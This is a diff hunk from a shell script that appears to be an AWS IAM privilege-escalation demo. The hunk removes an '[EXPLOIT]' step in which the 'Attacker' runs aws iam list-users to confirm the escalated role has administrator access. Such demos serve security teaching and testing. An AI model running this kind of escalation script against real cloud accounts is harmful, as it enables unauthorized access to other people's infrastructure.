@@ -190,15 +190,6 @@ echo -e "${YELLOW}Waiting 15 seconds for policy changes to propagate...${NC}"
 sleep 15
 echo ""
 
-# [EXPLOIT] Step 6: Verify admin access with the escalated role session
-echo -e "${YELLOW}Step 6: Verifying administrator access${NC}"
-echo "Testing admin permissions (listing IAM users)..."
-show_cmd "Attacker" "aws iam list-users --max-items 5 --query 'Users[*].UserName' --output text"
-IAM_USERS=$(aws iam list-users --max-items 5 --query 'Users[*].UserName' --output text)
-echo -e "${GREEN}✓ Successfully listed IAM users: $IAM_USERS${NC}"
-
-echo -e "${GREEN}✓ Confirmed administrator access!${NC}\n"
-
 # Clean up temp file
 rm -f /tmp/admin-policy-version.json
 
